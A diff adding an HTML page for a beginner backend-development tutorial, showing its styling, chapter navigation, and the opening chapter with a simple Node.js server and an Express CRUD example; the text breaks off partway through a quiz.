@@ -1,0 +1,4173 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Backend Mastery — From First Principles</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Playfair+Display:wght@700;900&family=IBM+Plex+Sans:wght@300;400;500;600&family=IBM+Plex+Mono:wght@400;500&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/styles/github-dark.min.css">
+<script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<style>
+  :root {
+    --bg: #080c14;
+    --surface: #0f1623;
+    --surface2: #161e2e;
+    --border: #1e2d40;
+    --accent: #f4a228;
+    --accent2: #e8892a;
+    --text: #cdd9e5;
+    --text-dim: #768390;
+    --text-bright: #f0f6fc;
+    --green: #3fb950;
+    --blue: #58a6ff;
+    --red: #f85149;
+    --purple: #bc8cff;
+    --teal: #2dd4bf;
+    --code-bg: #161b22;
+  }
+
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'IBM Plex Sans', sans-serif;
+    font-size: 15px;
+    line-height: 1.7;
+    display: flex;
+    min-height: 100vh;
+  }
+
+  /* ─── SIDEBAR ─── */
+  #sidebar {
+    width: 280px;
+    min-width: 280px;
+    background: var(--surface);
+    border-right: 1px solid var(--border);
+    height: 100vh;
+    position: sticky;
+    top: 0;
+    overflow-y: auto;
+    display: flex;
+    flex-direction: column;
+    z-index: 100;
+  }
+
+  #sidebar::-webkit-scrollbar { width: 4px; }
+  #sidebar::-webkit-scrollbar-thumb { background: var(--border); border-radius: 4px; }
+
+  .sidebar-header {
+    padding: 24px 20px 16px;
+    border-bottom: 1px solid var(--border);
+  }
+
+  .sidebar-logo {
+    font-family: 'Playfair Display', serif;
+    font-size: 18px;
+    color: var(--accent);
+    letter-spacing: -0.3px;
+  }
+
+  .sidebar-sub {
+    font-size: 11px;
+    color: var(--text-dim);
+    margin-top: 3px;
+    text-transform: uppercase;
+    letter-spacing: 1px;
+  }
+
+  .progress-bar-wrap {
+    padding: 12px 20px;
+    border-bottom: 1px solid var(--border);
+  }
+
+  .progress-label {
+    font-size: 11px;
+    color: var(--text-dim);
+    display: flex;
+    justify-content: space-between;
+    margin-bottom: 6px;
+  }
+
+  .progress-bar {
+    height: 3px;
+    background: var(--border);
+    border-radius: 2px;
+    overflow: hidden;
+  }
+
+  .progress-fill {
+    height: 100%;
+    background: linear-gradient(90deg, var(--accent), var(--teal));
+    border-radius: 2px;
+    transition: width 0.3s ease;
+  }
+
+  .nav-section {
+    padding: 8px 0;
+  }
+
+  .nav-section-label {
+    font-size: 10px;
+    text-transform: uppercase;
+    letter-spacing: 1.2px;
+    color: var(--text-dim);
+    padding: 8px 20px 4px;
+    font-weight: 600;
+  }
+
+  .nav-item {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    padding: 8px 20px;
+    cursor: pointer;
+    transition: all 0.15s;
+    border-left: 2px solid transparent;
+    color: var(--text-dim);
+    font-size: 13.5px;
+  }
+
+  .nav-item:hover { background: var(--surface2); color: var(--text); }
+
+  .nav-item.active {
+    background: var(--surface2);
+    color: var(--accent);
+    border-left-color: var(--accent);
+  }
+
+  .nav-item.done { color: var(--green); }
+  .nav-item.done .nav-dot { background: var(--green); }
+
+  .nav-num {
+    font-family: 'IBM Plex Mono', monospace;
+    font-size: 11px;
+    color: var(--text-dim);
+    min-width: 20px;
+  }
+
+  .nav-dot {
+    width: 6px;
+    height: 6px;
+    border-radius: 50%;
+    background: var(--border);
+    flex-shrink: 0;
+  }
+
+  /* ─── MAIN CONTENT ─── */
+  #main {
+    flex: 1;
+    overflow-y: auto;
+    padding: 0;
+  }
+
+  #main::-webkit-scrollbar { width: 6px; }
+  #main::-webkit-scrollbar-thumb { background: var(--border); border-radius: 3px; }
+
+  .page { display: none; }
+  .page.active { display: block; animation: fadeIn 0.3s ease; }
+
+  @keyframes fadeIn {
+    from { opacity: 0; transform: translateY(8px); }
+    to { opacity: 1; transform: translateY(0); }
+  }
+
+  /* ─── PAGE HERO ─── */
+  .page-hero {
+    padding: 48px 60px 32px;
+    border-bottom: 1px solid var(--border);
+    background: linear-gradient(135deg, var(--surface) 0%, var(--bg) 100%);
+    position: relative;
+    overflow: hidden;
+  }
+
+  .page-hero::before {
+    content: '';
+    position: absolute;
+    top: -60px; right: -60px;
+    width: 300px; height: 300px;
+    background: radial-gradient(circle, rgba(244,162,40,0.06) 0%, transparent 70%);
+    pointer-events: none;
+  }
+
+  .chapter-tag {
+    font-family: 'IBM Plex Mono', monospace;
+    font-size: 11px;
+    color: var(--accent);
+    text-transform: uppercase;
+    letter-spacing: 2px;
+    margin-bottom: 12px;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+  }
+
+  .chapter-tag::before {
+    content: '';
+    width: 24px;
+    height: 1px;
+    background: var(--accent);
+  }
+
+  .page-title {
+    font-family: 'Playfair Display', serif;
+    font-size: 42px;
+    color: var(--text-bright);
+    line-height: 1.15;
+    margin-bottom: 14px;
+    letter-spacing: -0.5px;
+  }
+
+  .page-desc {
+    font-size: 16px;
+    color: var(--text-dim);
+    max-width: 620px;
+    line-height: 1.65;
+  }
+
+  .page-meta {
+    display: flex;
+    gap: 20px;
+    margin-top: 20px;
+  }
+
+  .meta-chip {
+    font-size: 12px;
+    color: var(--text-dim);
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    padding: 4px 10px;
+    border-radius: 20px;
+    display: flex;
+    align-items: center;
+    gap: 5px;
+  }
+
+  /* ─── CONTENT BODY ─── */
+  .content-body {
+    padding: 40px 60px;
+    max-width: 900px;
+  }
+
+  h2 {
+    font-family: 'Playfair Display', serif;
+    font-size: 28px;
+    color: var(--text-bright);
+    margin: 40px 0 16px;
+    padding-bottom: 10px;
+    border-bottom: 1px solid var(--border);
+  }
+
+  h3 {
+    font-size: 18px;
+    font-weight: 600;
+    color: var(--text-bright);
+    margin: 28px 0 10px;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+  }
+
+  h3::before {
+    content: '▸';
+    color: var(--accent);
+    font-size: 14px;
+  }
+
+  h4 {
+    font-size: 15px;
+    font-weight: 600;
+    color: var(--accent);
+    margin: 20px 0 8px;
+    font-family: 'IBM Plex Mono', monospace;
+    letter-spacing: 0.3px;
+  }
+
+  p { margin-bottom: 14px; color: var(--text); }
+
+  strong { color: var(--text-bright); font-weight: 600; }
+
+  a { color: var(--blue); text-decoration: none; }
+  a:hover { text-decoration: underline; }
+
+  /* ─── ANALOGY BOX ─── */
+  .analogy {
+    background: linear-gradient(135deg, rgba(244,162,40,0.08) 0%, rgba(244,162,40,0.03) 100%);
+    border: 1px solid rgba(244,162,40,0.25);
+    border-radius: 10px;
+    padding: 20px 24px;
+    margin: 24px 0;
+    position: relative;
+  }
+
+  .analogy-label {
+    font-size: 10px;
+    text-transform: uppercase;
+    letter-spacing: 1.5px;
+    color: var(--accent);
+    font-weight: 600;
+    margin-bottom: 8px;
+    display: flex;
+    align-items: center;
+    gap: 6px;
+  }
+
+  .analogy-label::before { content: '🍕'; font-size: 14px; }
+
+  /* ─── CALLOUT BOXES ─── */
+  .callout {
+    border-radius: 8px;
+    padding: 16px 20px;
+    margin: 20px 0;
+    border-left: 3px solid;
+    font-size: 14px;
+  }
+
+  .callout.info { background: rgba(88,166,255,0.08); border-color: var(--blue); }
+  .callout.warn { background: rgba(244,162,40,0.08); border-color: var(--accent); }
+  .callout.tip { background: rgba(63,185,80,0.08); border-color: var(--green); }
+  .callout.danger { background: rgba(248,81,73,0.08); border-color: var(--red); }
+
+  .callout-title {
+    font-weight: 600;
+    font-size: 13px;
+    text-transform: uppercase;
+    letter-spacing: 0.5px;
+    margin-bottom: 6px;
+  }
+
+  .callout.info .callout-title { color: var(--blue); }
+  .callout.warn .callout-title { color: var(--accent); }
+  .callout.tip .callout-title { color: var(--green); }
+  .callout.danger .callout-title { color: var(--red); }
+
+  /* ─── CODE BLOCKS ─── */
+  .code-wrap {
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    overflow: hidden;
+    margin: 20px 0;
+  }
+
+  .code-header {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 10px 16px;
+    background: rgba(255,255,255,0.03);
+    border-bottom: 1px solid var(--border);
+  }
+
+  .code-title {
+    font-family: 'IBM Plex Mono', monospace;
+    font-size: 12px;
+    color: var(--text-dim);
+    display: flex;
+    align-items: center;
+    gap: 8px;
+  }
+
+  .lang-badge {
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    padding: 2px 7px;
+    font-size: 10px;
+    color: var(--accent);
+    font-family: 'IBM Plex Mono', monospace;
+  }
+
+  .copy-btn {
+    font-size: 11px;
+    color: var(--text-dim);
+    background: none;
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    padding: 3px 8px;
+    cursor: pointer;
+    font-family: 'IBM Plex Sans', sans-serif;
+    transition: all 0.15s;
+  }
+
+  .copy-btn:hover { border-color: var(--text-dim); color: var(--text); }
+
+  pre {
+    margin: 0 !important;
+    padding: 20px !important;
+    background: transparent !important;
+    font-size: 13px !important;
+    line-height: 1.6 !important;
+    overflow-x: auto;
+  }
+
+  code { font-family: 'IBM Plex Mono', monospace !important; }
+
+  p code, li code {
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    padding: 1px 6px;
+    font-size: 13px;
+    color: var(--teal);
+  }
+
+  /* ─── TABLES ─── */
+  table {
+    width: 100%;
+    border-collapse: collapse;
+    margin: 20px 0;
+    font-size: 14px;
+  }
+
+  th {
+    background: var(--surface2);
+    color: var(--text-bright);
+    font-weight: 600;
+    padding: 10px 14px;
+    text-align: left;
+    border-bottom: 1px solid var(--border);
+    font-size: 12px;
+    text-transform: uppercase;
+    letter-spacing: 0.5px;
+  }
+
+  td {
+    padding: 10px 14px;
+    border-bottom: 1px solid var(--border);
+    color: var(--text);
+  }
+
+  tr:last-child td { border-bottom: none; }
+  tr:hover td { background: rgba(255,255,255,0.02); }
+
+  /* ─── FLOW DIAGRAMS ─── */
+  .flow-diagram {
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 24px;
+    margin: 20px 0;
+    text-align: center;
+  }
+
+  .flow-row {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 0;
+    flex-wrap: wrap;
+    margin: 8px 0;
+  }
+
+  .flow-box {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 10px 16px;
+    font-size: 13px;
+    font-family: 'IBM Plex Mono', monospace;
+    color: var(--text-bright);
+    white-space: nowrap;
+  }
+
+  .flow-box.accent { border-color: var(--accent); color: var(--accent); }
+  .flow-box.green { border-color: var(--green); color: var(--green); }
+  .flow-box.blue { border-color: var(--blue); color: var(--blue); }
+  .flow-box.purple { border-color: var(--purple); color: var(--purple); }
+
+  .flow-arrow {
+    color: var(--text-dim);
+    padding: 0 10px;
+    font-size: 18px;
+  }
+
+  /* ─── QUIZ ─── */
+  .quiz {
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 24px;
+    margin: 30px 0;
+  }
+
+  .quiz-title {
+    font-size: 13px;
+    color: var(--accent);
+    text-transform: uppercase;
+    letter-spacing: 1px;
+    font-weight: 600;
+    margin-bottom: 12px;
+  }
+
+  .quiz-q {
+    font-size: 15px;
+    color: var(--text-bright);
+    margin-bottom: 16px;
+    font-weight: 500;
+  }
+
+  .quiz-options {
+    display: flex;
+    flex-direction: column;
+    gap: 8px;
+  }
+
+  .quiz-opt {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 10px 14px;
+    cursor: pointer;
+    font-size: 14px;
+    transition: all 0.15s;
+    display: flex;
+    align-items: center;
+    gap: 10px;
+  }
+
+  .quiz-opt:hover { border-color: var(--accent); color: var(--text-bright); }
+  .quiz-opt.correct { background: rgba(63,185,80,0.1); border-color: var(--green); color: var(--green); }
+  .quiz-opt.wrong { background: rgba(248,81,73,0.1); border-color: var(--red); color: var(--red); }
+
+  .quiz-feedback {
+    margin-top: 12px;
+    font-size: 13px;
+    padding: 10px;
+    border-radius: 6px;
+    display: none;
+  }
+
+  .quiz-feedback.show { display: block; }
+  .quiz-feedback.correct { background: rgba(63,185,80,0.1); color: var(--green); }
+  .quiz-feedback.wrong { background: rgba(248,81,73,0.1); color: var(--red); }
+
+  /* ─── STATUS CODES TABLE ─── */
+  .status-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(200px, 1fr));
+    gap: 10px;
+    margin: 16px 0;
+  }
+
+  .status-card {
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 12px;
+    border-left: 3px solid var(--text-dim);
+  }
+
+  .status-card.s2xx { border-left-color: var(--green); }
+  .status-card.s3xx { border-left-color: var(--blue); }
+  .status-card.s4xx { border-left-color: var(--accent); }
+  .status-card.s5xx { border-left-color: var(--red); }
+
+  .status-num {
+    font-family: 'IBM Plex Mono', monospace;
+    font-size: 22px;
+    font-weight: 500;
+    color: var(--text-bright);
+  }
+
+  .status-name {
+    font-size: 12px;
+    color: var(--text-dim);
+    margin-top: 2px;
+  }
+
+  .status-desc {
+    font-size: 12px;
+    color: var(--text);
+    margin-top: 6px;
+    line-height: 1.5;
+  }
+
+  /* ─── INTERVIEW TIPS ─── */
+  .interview-tip {
+    background: linear-gradient(135deg, rgba(188,140,255,0.08), rgba(188,140,255,0.03));
+    border: 1px solid rgba(188,140,255,0.2);
+    border-radius: 10px;
+    padding: 18px 22px;
+    margin: 20px 0;
+  }
+
+  .interview-label {
+    font-size: 11px;
+    text-transform: uppercase;
+    letter-spacing: 1.5px;
+    color: var(--purple);
+    font-weight: 600;
+    margin-bottom: 8px;
+  }
+
+  /* ─── LIST STYLES ─── */
+  ul, ol {
+    padding-left: 20px;
+    margin: 12px 0 16px;
+  }
+
+  li {
+    margin-bottom: 7px;
+    color: var(--text);
+  }
+
+  li strong { color: var(--text-bright); }
+
+  /* ─── NAVIGATION BUTTONS ─── */
+  .page-nav {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    padding: 30px 60px 50px;
+    border-top: 1px solid var(--border);
+    margin-top: 40px;
+  }
+
+  .nav-btn {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    padding: 10px 20px;
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    cursor: pointer;
+    font-size: 14px;
+    background: var(--surface);
+    color: var(--text);
+    transition: all 0.15s;
+    font-family: 'IBM Plex Sans', sans-serif;
+  }
+
+  .nav-btn:hover { border-color: var(--accent); color: var(--accent); }
+  .nav-btn.primary { background: var(--accent); border-color: var(--accent); color: #000; font-weight: 600; }
+  .nav-btn.primary:hover { background: var(--accent2); }
+  .nav-btn:disabled { opacity: 0.3; cursor: not-allowed; }
+
+  /* ─── HIGHLIGHT INLINE ─── */
+  .hl { color: var(--accent); }
+  .hl-green { color: var(--green); }
+  .hl-blue { color: var(--blue); }
+  .hl-red { color: var(--red); }
+
+  /* ─── SCROLLBAR ─── */
+  ::-webkit-scrollbar { width: 8px; height: 8px; }
+  ::-webkit-scrollbar-track { background: var(--bg); }
+  ::-webkit-scrollbar-thumb { background: var(--border); border-radius: 4px; }
+
+  /* ─── GRID CARDS ─── */
+  .card-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(240px, 1fr));
+    gap: 14px;
+    margin: 20px 0;
+  }
+
+  .card {
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 18px;
+    transition: border-color 0.15s;
+  }
+
+  .card:hover { border-color: var(--text-dim); }
+
+  .card-icon { font-size: 24px; margin-bottom: 10px; }
+  .card-title { font-weight: 600; color: var(--text-bright); margin-bottom: 6px; }
+  .card-body { font-size: 13px; color: var(--text-dim); line-height: 1.5; }
+
+  /* ─── STEPS ─── */
+  .steps { margin: 16px 0; }
+
+  .step {
+    display: flex;
+    gap: 16px;
+    margin-bottom: 20px;
+    position: relative;
+  }
+
+  .step::before {
+    content: '';
+    position: absolute;
+    left: 17px;
+    top: 38px;
+    bottom: -20px;
+    width: 1px;
+    background: var(--border);
+  }
+
+  .step:last-child::before { display: none; }
+
+  .step-num {
+    width: 34px;
+    height: 34px;
+    border-radius: 50%;
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-family: 'IBM Plex Mono', monospace;
+    font-size: 13px;
+    color: var(--accent);
+    flex-shrink: 0;
+    z-index: 1;
+  }
+
+  .step-content { flex: 1; padding-top: 6px; }
+  .step-title { font-weight: 600; color: var(--text-bright); margin-bottom: 6px; }
+  .step-body { font-size: 14px; color: var(--text); }
+
+  /* ─── COMPARISON ─── */
+  .compare {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 16px;
+    margin: 20px 0;
+  }
+
+  .compare-col {
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 18px;
+  }
+
+  .compare-col.good { border-top: 2px solid var(--green); }
+  .compare-col.bad { border-top: 2px solid var(--red); }
+
+  .compare-title {
+    font-weight: 600;
+    margin-bottom: 12px;
+    font-size: 14px;
+  }
+
+  .compare-col.good .compare-title { color: var(--green); }
+  .compare-col.bad .compare-title { color: var(--red); }
+
+  .compare-list { list-style: none; padding: 0; }
+  .compare-list li { font-size: 13.5px; padding: 5px 0; border-bottom: 1px solid var(--border); }
+  .compare-list li:last-child { border-bottom: none; }
+</style>
+</head>
+<body>
+
+<!-- ─── SIDEBAR ─── -->
+<nav id="sidebar">
+  <div class="sidebar-header">
+    <div class="sidebar-logo">Backend Mastery</div>
+    <div class="sidebar-sub">From First Principles</div>
+  </div>
+  <div class="progress-bar-wrap">
+    <div class="progress-label">
+      <span>Progress</span>
+      <span id="progress-text">0 / 10</span>
+    </div>
+    <div class="progress-bar">
+      <div class="progress-fill" id="progress-fill" style="width:0%"></div>
+    </div>
+  </div>
+  <div class="nav-section">
+    <div class="nav-section-label">Fundamentals</div>
+    <div class="nav-item active" onclick="goTo(0)">
+      <span class="nav-num">01</span>
+      <div class="nav-dot" id="dot-0"></div>
+      What is a Backend?
+    </div>
+    <div class="nav-item" onclick="goTo(1)">
+      <span class="nav-num">02</span>
+      <div class="nav-dot" id="dot-1"></div>
+      HTTP & The Web
+    </div>
+    <div class="nav-item" onclick="goTo(2)">
+      <span class="nav-num">03</span>
+      <div class="nav-dot" id="dot-2"></div>
+      APIs & REST
+    </div>
+  </div>
+  <div class="nav-section">
+    <div class="nav-section-label">Data Layer</div>
+    <div class="nav-item" onclick="goTo(3)">
+      <span class="nav-num">04</span>
+      <div class="nav-dot" id="dot-3"></div>
+      Databases & SQL
+    </div>
+    <div class="nav-item" onclick="goTo(4)">
+      <span class="nav-num">05</span>
+      <div class="nav-dot" id="dot-4"></div>
+      NoSQL & Redis
+    </div>
+  </div>
+  <div class="nav-section">
+    <div class="nav-section-label">Auth & Security</div>
+    <div class="nav-item" onclick="goTo(5)">
+      <span class="nav-num">06</span>
+      <div class="nav-dot" id="dot-5"></div>
+      Auth, JWT & OAuth
+    </div>
+    <div class="nav-item" onclick="goTo(6)">
+      <span class="nav-num">07</span>
+      <div class="nav-dot" id="dot-6"></div>
+      Security & OWASP
+    </div>
+  </div>
+  <div class="nav-section">
+    <div class="nav-section-label">Scale & Performance</div>
+    <div class="nav-item" onclick="goTo(7)">
+      <span class="nav-num">08</span>
+      <div class="nav-dot" id="dot-7"></div>
+      Caching & Queues
+    </div>
+    <div class="nav-item" onclick="goTo(8)">
+      <span class="nav-num">09</span>
+      <div class="nav-dot" id="dot-8"></div>
+      Scaling & Architecture
+    </div>
+    <div class="nav-item" onclick="goTo(9)">
+      <span class="nav-num">10</span>
+      <div class="nav-dot" id="dot-9"></div>
+      System Design & Interviews
+    </div>
+  </div>
+</nav>
+
+<!-- ─── MAIN ─── -->
+<main id="main">
+
+<!-- ══════════════════════════════════════════
+     PAGE 0 — WHAT IS A BACKEND?
+══════════════════════════════════════════ -->
+<div class="page active" id="page-0">
+  <div class="page-hero">
+    <div class="chapter-tag">Chapter 01</div>
+    <h1 class="page-title">What is a Backend?</h1>
+    <p class="page-desc">Before writing a single line of code, you need to understand what a backend <em>actually is</em> — and why it exists. Let's build the mental model from scratch.</p>
+    <div class="page-meta">
+      <span class="meta-chip">⏱ 20 min read</span>
+      <span class="meta-chip">🔰 Beginner</span>
+      <span class="meta-chip">🧠 First Principles</span>
+    </div>
+  </div>
+
+  <div class="content-body">
+
+    <h2>The Big Picture</h2>
+
+    <p>Every app you've ever used — Instagram, Uber, Spotify, Gmail — has two parts: what you <strong>see and touch</strong> (the frontend), and the invisible engine that makes it all <strong>actually work</strong> (the backend).</p>
+
+    <div class="analogy">
+      <div class="analogy-label">Real World Analogy — The Restaurant</div>
+      <p>Think of a restaurant. You walk in, sit down, and see a menu. You order food, it arrives, you eat. <strong>That's the frontend experience</strong> — everything you directly interact with.</p>
+      <p style="margin-top:10px;">But behind the kitchen doors? Chefs cooking, suppliers delivering ingredients, managers tracking inventory, accountants processing payments. <strong>That's the backend</strong> — all the invisible machinery that makes your meal possible.</p>
+    </div>
+
+    <h2>The Client-Server Model</h2>
+    <p>All of the internet is built on a simple idea: <strong>clients ask, servers answer</strong>. Every time you open a website, your browser (the <span class="hl">client</span>) sends a request to a computer somewhere in the world (the <span class="hl">server</span>), which sends back data.</p>
+
+    <div class="flow-diagram">
+      <div style="margin-bottom:8px; font-size:12px; color:var(--text-dim); text-transform:uppercase; letter-spacing:1px;">Request / Response Cycle</div>
+      <div class="flow-row">
+        <div class="flow-box accent">Browser (Client)</div>
+        <div class="flow-arrow">──── Request ────▶</div>
+        <div class="flow-box green">Backend Server</div>
+      </div>
+      <div class="flow-row">
+        <div class="flow-box accent">Browser (Client)</div>
+        <div class="flow-arrow">◀── Response ────</div>
+        <div class="flow-box green">Backend Server</div>
+      </div>
+      <div style="margin-top:16px; font-size:12px; color:var(--text-dim)">The server may also talk to a database, cache, or other services</div>
+      <div class="flow-row" style="margin-top:8px">
+        <div class="flow-box green">Backend Server</div>
+        <div class="flow-arrow">⇄</div>
+        <div class="flow-box blue">Database</div>
+        <div class="flow-arrow">|</div>
+        <div class="flow-box purple">Cache</div>
+        <div class="flow-arrow">|</div>
+        <div class="flow-box">3rd Party APIs</div>
+      </div>
+    </div>
+
+    <h2>What Does a Backend Actually Do?</h2>
+
+    <div class="card-grid">
+      <div class="card">
+        <div class="card-icon">📦</div>
+        <div class="card-title">Serves Data</div>
+        <div class="card-body">Fetches, filters, and formats data from databases and returns it to clients — e.g., your Twitter feed, your bank balance.</div>
+      </div>
+      <div class="card">
+        <div class="card-icon">🔒</div>
+        <div class="card-title">Handles Auth</div>
+        <div class="card-body">Verifies who you are (authentication) and what you're allowed to do (authorization).</div>
+      </div>
+      <div class="card">
+        <div class="card-icon">💾</div>
+        <div class="card-title">Persists State</div>
+        <div class="card-body">Saves data so it survives beyond a session. Your Instagram photos exist because a server stored them.</div>
+      </div>
+      <div class="card">
+        <div class="card-icon">⚙️</div>
+        <div class="card-title">Business Logic</div>
+        <div class="card-body">Enforces rules: "you can't withdraw more than your balance", "free users get 3 exports/month".</div>
+      </div>
+      <div class="card">
+        <div class="card-icon">🔗</div>
+        <div class="card-title">Integrations</div>
+        <div class="card-body">Talks to external services: Stripe for payments, Twilio for SMS, OpenAI for AI features.</div>
+      </div>
+      <div class="card">
+        <div class="card-icon">📡</div>
+        <div class="card-title">Real-time Events</div>
+        <div class="card-body">Pushes live data to clients: chat messages, live sports scores, stock prices via WebSockets.</div>
+      </div>
+    </div>
+
+    <h2>Your First Backend Server</h2>
+
+    <p>Let's write the simplest possible backend — an HTTP server in Node.js. This handles every concept we'll build on for the rest of this guide.</p>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title">
+          <span class="lang-badge">JavaScript</span>
+          server.js — The world's simplest backend
+        </div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">// The built-in Node.js HTTP module — no dependencies needed!
+const http = require('http');
+
+// A server is just a function that receives a request
+// and writes a response. That's it. Everything else is details.
+const server = http.createServer((request, response) => {
+  
+  // What did the client ask for?
+  console.log(`${request.method} ${request.url}`);
+  // e.g. "GET /users" or "POST /login"
+
+  // Route the request based on URL
+  if (request.url === '/') {
+    response.writeHead(200, { 'Content-Type': 'text/plain' });
+    response.end('Hello from the backend!');
+  
+  } else if (request.url === '/time') {
+    const data = { time: new Date().toISOString() };
+    response.writeHead(200, { 'Content-Type': 'application/json' });
+    response.end(JSON.stringify(data));
+    // Returns: {"time":"2024-01-15T10:30:00.000Z"}
+  
+  } else {
+    // Nothing matched — send a 404
+    response.writeHead(404, { 'Content-Type': 'application/json' });
+    response.end(JSON.stringify({ error: 'Route not found' }));
+  }
+});
+
+// Bind the server to port 3000 — the server is now "listening"
+server.listen(3000, () => {
+  console.log('🚀 Server running at http://localhost:3000');
+});</code></pre>
+    </div>
+
+    <div class="callout info">
+      <div class="callout-title">💡 What just happened?</div>
+      Run <code>node server.js</code>, then visit <code>http://localhost:3000</code> in your browser. Your browser (client) sent a GET request to your server, and the server replied with text. That's the entire internet in 30 lines.
+    </div>
+
+    <h2>Backend Languages — Pick Your Weapon</h2>
+    <p>The backend doesn't care <em>what</em> language you use. Any language that can read/write over a network can be a backend. Here's how they compare:</p>
+
+    <table>
+      <thead>
+        <tr><th>Language</th><th>Framework</th><th>Best For</th><th>Companies Using It</th></tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td><strong>JavaScript/Node.js</strong></td>
+          <td>Express, Fastify, NestJS</td>
+          <td>APIs, real-time apps, I/O heavy</td>
+          <td>Netflix, LinkedIn, Uber</td>
+        </tr>
+        <tr>
+          <td><strong>Python</strong></td>
+          <td>Django, FastAPI, Flask</td>
+          <td>Data, ML, rapid prototyping</td>
+          <td>Instagram, Spotify, Dropbox</td>
+        </tr>
+        <tr>
+          <td><strong>Go</strong></td>
+          <td>net/http, Gin, Echo</td>
+          <td>High performance, microservices</td>
+          <td>Google, Docker, Cloudflare</td>
+        </tr>
+        <tr>
+          <td><strong>Java</strong></td>
+          <td>Spring Boot</td>
+          <td>Enterprise, high reliability</td>
+          <td>Amazon, Twitter, LinkedIn</td>
+        </tr>
+        <tr>
+          <td><strong>Rust</strong></td>
+          <td>Axum, Actix</td>
+          <td>Systems, ultra-low latency</td>
+          <td>Discord, Cloudflare Workers</td>
+        </tr>
+      </tbody>
+    </table>
+
+    <div class="callout tip">
+      <div class="callout-title">✅ What should you learn?</div>
+      <strong>Node.js + Express</strong> for your first backend. It's JavaScript (same as frontend), has massive community support, and is used by huge companies. Once you grasp the concepts, switching languages is straightforward.
+    </div>
+
+    <h2>Express.js — The Industry Standard</h2>
+    <p>Raw Node.js is verbose. Express wraps it in a cleaner API. It's the most used backend framework in the world.</p>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>Express server with routing</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">const express = require('express');
+const app = express();
+
+// Middleware: parse incoming JSON bodies
+// Without this, req.body would be undefined
+app.use(express.json());
+
+// ── Fake in-memory "database" ──
+let users = [
+  { id: 1, name: 'Alice', email: 'alice@example.com' },
+  { id: 2, name: 'Bob',   email: 'bob@example.com'   },
+];
+
+// GET /users — return all users
+app.get('/users', (req, res) => {
+  res.json({ success: true, data: users });
+});
+
+// GET /users/:id — return a single user
+app.get('/users/:id', (req, res) => {
+  const user = users.find(u => u.id === Number(req.params.id));
+  
+  if (!user) {
+    return res.status(404).json({ success: false, message: 'User not found' });
+  }
+  
+  res.json({ success: true, data: user });
+});
+
+// POST /users — create a new user
+app.post('/users', (req, res) => {
+  const { name, email } = req.body;
+  
+  // Basic validation
+  if (!name || !email) {
+    return res.status(400).json({ 
+      success: false, 
+      message: 'name and email are required' 
+    });
+  }
+  
+  const newUser = { id: Date.now(), name, email };
+  users.push(newUser);
+  
+  res.status(201).json({ success: true, data: newUser });
+  // 201 = "Created" — a new resource was made
+});
+
+// DELETE /users/:id — remove a user
+app.delete('/users/:id', (req, res) => {
+  const idx = users.findIndex(u => u.id === Number(req.params.id));
+  
+  if (idx === -1) {
+    return res.status(404).json({ success: false, message: 'User not found' });
+  }
+  
+  users.splice(idx, 1);
+  res.status(204).send(); // 204 = "No Content" — success, nothing to return
+});
+
+app.listen(3000, () => console.log('Server on :3000'));</code></pre>
+    </div>
+
+    <div class="interview-tip">
+      <div class="interview-label">🎯 Interview Insight</div>
+      <p>Be ready to explain the difference between a <strong>web server</strong> (software handling HTTP, e.g., Express, Nginx) and an <strong>application server</strong> (runs your business logic). In practice they often overlap, but enterprise setups separate them. Also know: a backend can be a <strong>monolith</strong> (one big app) or <strong>microservices</strong> (many small services) — we'll cover this in Chapter 9.</p>
+    </div>
+
+    <div class="quiz">
+      <div class="quiz-title">🧠 Quick Check</div>
+      <div class="quiz-q">Which of these is primarily a <em>backend</em> concern?</div>
+      <div class="quiz-options">
+        <div class="quiz-opt" onclick="quiz(this, false)"><span>A</span> Styling a button with CSS</div>
+        <div class="quiz-opt" onclick="quiz(this, true)"><span>B</span> Verifying a user's password against a hash in the database</div>
